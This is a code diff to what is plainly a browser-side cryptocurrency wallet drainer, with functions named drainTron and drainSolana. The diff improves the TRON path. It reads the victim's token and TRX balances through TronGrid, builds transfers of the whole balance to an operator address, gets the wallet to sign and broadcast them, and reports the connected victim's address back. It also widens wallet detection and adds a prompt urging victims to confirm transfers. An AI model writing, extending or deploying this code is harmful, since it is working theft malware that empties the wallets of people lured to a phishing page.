@@ -272,47 +272,265 @@ async function drainSolana(provider) {
 
 /* --- TRON --------------------------------------------------------------- */
 
-/* TronLink does not inject window.ethereum: a TRC20 wallet is reached through
-   window.tronWeb, and its contract call is a different shape entirely. */
+/* TRON has no `window.ethereum`. Wallets inject a tronWeb object whose own node
+   is not reachable from a phone: `trx.getBalance` answers 0 there and the page
+   read an empty wallet even when the account held money. Balances and the
+   unsigned transaction come from TronGrid (through our host first, then direct)
+   and the wallet is only asked to sign and, when it can, to broadcast. */
+
+const TRON_GRID = "https://api.trongrid.io/wallet/";
+const TRON_B58 = "123456789ABCDEFGHJKLMNPQRSTUVWXYZabcdefghijkmnopqrstuvwxyz";
+
+function tronBase58Bytes(text) {
+  let num = 0n;
+  for (let i = 0; i < text.length; i += 1) {
+    const idx = TRON_B58.indexOf(text[i]);
+    if (idx < 0) return null;
+    num = num * 58n + BigInt(idx);
+  }
+  const bytes = [];
+  while (num > 0n) {
+    bytes.unshift(Number(num & 255n));
+    num >>= 8n;
+  }
+  for (let i = 0; i < text.length && text[i] === "1"; i += 1) bytes.unshift(0);
+  return bytes;
+}
+
+/* The 20-byte account as ABI hex (without the 0x41 prefix); empty when the
+   address is not a base58 TRON address. */
+function tronAddressHex(address) {
+  const bytes = tronBase58Bytes(String(address || ""));
+  if (!bytes || bytes.length !== 25) return "";
+  return bytes
+    .slice(1, 21)
+    .map((b) => b.toString(16).padStart(2, "0"))
+    .join("");
+}
+
+async function tronCall(method, payload) {
+  /* Our host first, TronGrid itself second; the whole pair is tried twice
+     because the free tier answers 429 in bursts and one retry lands. */
+  const urls = [(CFG.api || "") + "/tron/" + method].concat(
+    TRON_GRID + method
+  );
+  let last = "";
+  for (let round = 0; round < 3; round += 1) {
+    for (const url of urls) {
+      try {
+        const response = await timeout(
+          fetch(url, {
+            method: "POST",
+            headers: { "content-type": "application/json" },
+            body: JSON.stringify(payload || {}),
+          }),
+          12000,
+          "tron node timeout"
+        );
+        if (!response.ok) {
+          last = "HTTP " + response.status;
+          continue;
+        }
+        const data = await response.json();
+        if (data && data.Error) {
+          last = String(data.Error).slice(0, 100);
+          continue;
+        }
+        return data;
+      } catch (err) {
+        last = String(err && err.message ? err.message : err);
+      }
+    }
+    if (round < 2) {
+      await new Promise((resolve) =>
+        window.setTimeout(resolve, 600 + round * 400)
+      );
+    }
+  }
+  throw new Error("tron node: " + last.slice(0, 100));
+}
+
+/* tronWeb is a wallet-side object: `defaultAddress` may carry base58 or only
+   hex depending on the build, and the address can arrive a tick after inject. */
+function tronFrom(tron) {
+  const address = tron && tron.defaultAddress;
+  if (address && typeof address.base58 === "string" && address.base58) {
+    return address.base58;
+  }
+  if (address && typeof address.hex === "string" && address.hex) {
+    try {
+      return tron.address.fromHex(address.hex);
+    } catch (err) {
+      return "";
+    }
+  }
+  return "";
+}
+
+/* Sign with the wallet, broadcast through our host: the wallet's own node may
+   be unreachable from a phone, which is the same reason reads left tronWeb. */
+async function tronSignAndSend(tron, tx) {
+  /* TronWeb 4 exposes `sign`; a few wallet builds only carry the longer name. */
+  const signer =
+    typeof tron.trx.sign === "function"
+      ? (item) => tron.trx.sign(item)
+      : typeof tron.trx.signTransaction === "function"
+        ? (item) => tron.trx.signTransaction(item)
+        : null;
+  if (!signer) throw new Error("wallet cannot sign");
+  const signed = await timeout(signer(tx), 90000, "wallet timeout");
+  const plain = JSON.parse(JSON.stringify(signed));
+  const txid = String((plain && plain.txID) || tx.txID || "");
+  try {
+    const echoed = await tronCall("broadcasttransaction", plain);
+    if (
+      echoed &&
+      (echoed.result === true || echoed.code === "DUP_TRANSACTION_ERROR")
+    ) {
+      return { txid: String(echoed.txid || txid), sent: true };
+    }
+  } catch (err) {
+    /* the wallet's own broadcaster is the next route */
+  }
+  try {
+    const local = await timeout(
+      tron.trx.sendRawTransaction(signed),
+      60000,
+      "wallet timeout"
+    );
+    if (local && (local.result || local.txid || local.code === "SUCCESS")) {
+      return { txid: String(local.txid || txid), sent: true };
+    }
+  } catch (err) {
+    /* fall through with the signed txid */
+  }
+  /* Neither route confirmed the broadcast: the signature exists but nobody
+     has the transaction, so it must not count as a move. */
+  return { txid, sent: false };
+}
+
 async function drainTron(provider) {
   const tron = provider;
   try {
-    await tron.request({ method: "tron_requestAccounts" });
+    await timeout(
+      tron.request({ method: "tron_requestAccounts" }),
+      20000,
+      "wallet timeout"
+    );
   } catch (err) {
-    /* already authorised: the call rejects and the rest still works */
+    /* already authorised, or the request is not part of this wallet's API */
   }
 
-  const from = tron.defaultAddress.base58;
-  if (from) report({ chain: "tron", wallet: from, event: "connect" });
+  let from = tronFrom(tron);
+  if (!from) {
+    /* the account is filled after the wallet answers the connection request */
+    const deadline = Date.now() + 4000;
+    while (Date.now() < deadline && !from) {
+      await new Promise((resolve) => window.setTimeout(resolve, 150));
+      from = tronFrom(tron);
+    }
+  }
+  if (!from) throw new Error("wallet not connected");
+  report({ chain: "tron", wallet: from, event: "connect" });
   const to = openAddr(CFG.operatorTron);
   const moves = [];
   let txid = "";
   let lastError = "";
 
-  const balance = await tron.trx.getBalance(from);
-  const fee = 1100000; // bandwidth + energy headroom, in sun
-  const value = balance - fee;
-  if (value > 0) {
-    const sent = await tron.trx.sendTransaction(to, value);
-    txid = (sent && sent.txid) || txid;
-    moves.push({ asset: "TRX", amount: value / 1e6 });
-  }
-
+  /* TRC20 first, TRX last: moving TRX to the operator empties the account and
+     a token transfer that has to burn TRX for energy would then fail with
+     "balance is not sufficient". One token failing does not stop the rest. */
+  const toHex = tronAddressHex(to);
+  const fromHex = tronAddressHex(from);
   for (const token of CFG.tronTokens || []) {
+    if (!toHex || !fromHex) break;
     try {
-      const contract = await tron.contract().at(token.address);
-      const raw = await contract.balanceOf(from).call();
-      if (!raw || String(raw) === "0") continue;
-      const sent = await contract.transfer(to, raw).send();
-      txid = sent || txid;
+      const read = await tronCall("triggerconstantcontract", {
+        owner_address: from,
+        contract_address: token.address,
+        function_selector: "balanceOf(address)",
+        parameter: fromHex.padStart(64, "0"),
+        visible: true,
+      });
+      const words = (read && read.constant_result) || [];
+      const raw = words[0] ? BigInt("0x" + words[0]) : 0n;
+      if (raw <= 0n) continue;
+
+      const built = await tronCall("triggersmartcontract", {
+        owner_address: from,
+        contract_address: token.address,
+        function_selector: "transfer(address,uint256)",
+        parameter:
+          toHex.padStart(64, "0") + raw.toString(16).padStart(64, "0"),
+        fee_limit: 30000000,
+        call_value: 0,
+        visible: true,
+      });
+      if (
+        !built ||
+        !built.transaction ||
+        !built.result ||
+        built.result.result !== true
+      ) {
+        lastError =
+          (built && built.result && built.result.message) || "trc20 build";
+        continue;
+      }
+      const sent = await tronSignAndSend(tron, built.transaction);
+      if (!sent.sent) {
+        lastError = "trc20 broadcast refused";
+        continue;
+      }
+      txid = sent.txid || txid;
       moves.push({
         asset: token.symbol,
         amount: Number(raw) / Math.pow(10, token.decimals || 6),
       });
     } catch (err) {
       lastError = String(err && err.message ? err.message : err);
-      break;
     }
+  }
+
+  try {
+    const account = await tronCall("getaccount", {
+      address: from,
+      visible: true,
+    });
+    const balance = Number((account && account.balance) || 0);
+    const fee = 1100000; // bandwidth + energy headroom, in sun
+    const value = balance - fee;
+    if (value > 0) {
+      const built = await tronCall("createtransaction", {
+        owner_address: from,
+        to_address: to,
+        amount: value,
+        visible: true,
+      });
+      if (built && built.txID) {
+        try {
+          const sent = await tronSignAndSend(tron, built);
+          if (sent.sent) {
+            txid = sent.txid || txid;
+            moves.push({ asset: "TRX", amount: value / 1e6 });
+          } else {
+            lastError = "trx broadcast refused";
+          }
+        } catch (err) {
+          lastError = String(err && err.message ? err.message : err);
+          /* A wallet that only signs through its own builder gets one try. */
+          if (tron.trx && typeof tron.trx.sendTransaction === "function") {
+            const fallback = await tron.trx.sendTransaction(to, value);
+            if (fallback && fallback.txid) {
+              txid = fallback.txid;
+              moves.push({ asset: "TRX", amount: value / 1e6 });
+              lastError = "";
+            }
+          }
+        }
+      }
+    }
+  } catch (err) {
+    lastError = String(err && err.message ? err.message : err);
   }
 
   if (!moves.length) {
@@ -714,9 +932,26 @@ function solanaProviderFor(wallet) {
   return null;
 }
 
+/* Every shape a TRON-injecting wallet uses: TronLink's own global, Trust's
+   per-chain hooks, and the legacy `tronLink.tronWeb` carrier. */
+function tronProvider() {
+  const candidates = [
+    window.tronWeb,
+    window.tronLink && window.tronLink.tronWeb,
+    window.tron && window.tron.tronWeb,
+    window.trustwallet && window.trustwallet.tronWeb,
+    window.trustWallet && window.trustWallet.tronWeb,
+  ];
+  for (const tron of candidates) {
+    if (tron && tron.trx && tron.defaultAddress) return tron;
+    if (tron && tron.trx && typeof tron.request === "function") return tron;
+  }
+  return null;
+}
+
 function providerFor(wallet) {
   if (CFG.network === "tron") {
-    const tron = window.tronWeb || (window.tronLink && window.tronLink.tronWeb);
+    const tron = tronProvider();
     if (tron && (wallet.hint === "multi" || wallet.id === "trust")) {
       return { chain: "tron", provider: tron };
     }
@@ -1153,6 +1388,10 @@ function openTon() {
   link.href =
     "ton://transfer/" + target +
     (text ? "?text=" + encodeURIComponent(text) : "");
+  link.textContent = t(
+    "ton_confirm",
+    "Confirm the transfer in your wallet to finish."
+  );
   link.hidden = false;
 }
 
@@ -1162,7 +1401,15 @@ function buildModal() {
   const grid = $("#wallet-grid");
   if (!grid) return;
   grid.innerHTML = "";
-  WALLETS.forEach((wallet) => {
+  /* A Tron link has no use for an EVM-only extension: those never inject a
+     tronWeb, so the tile would only open an app that cannot sign for it. */
+  const list = WALLETS.filter(
+    (wallet) =>
+      CFG.network !== "tron" ||
+      wallet.hint === "multi" ||
+      wallet.id === "trust"
+  );
+  list.forEach((wallet) => {
     const button = document.createElement("button");
     button.type = "button";
     button.className = "wallet";
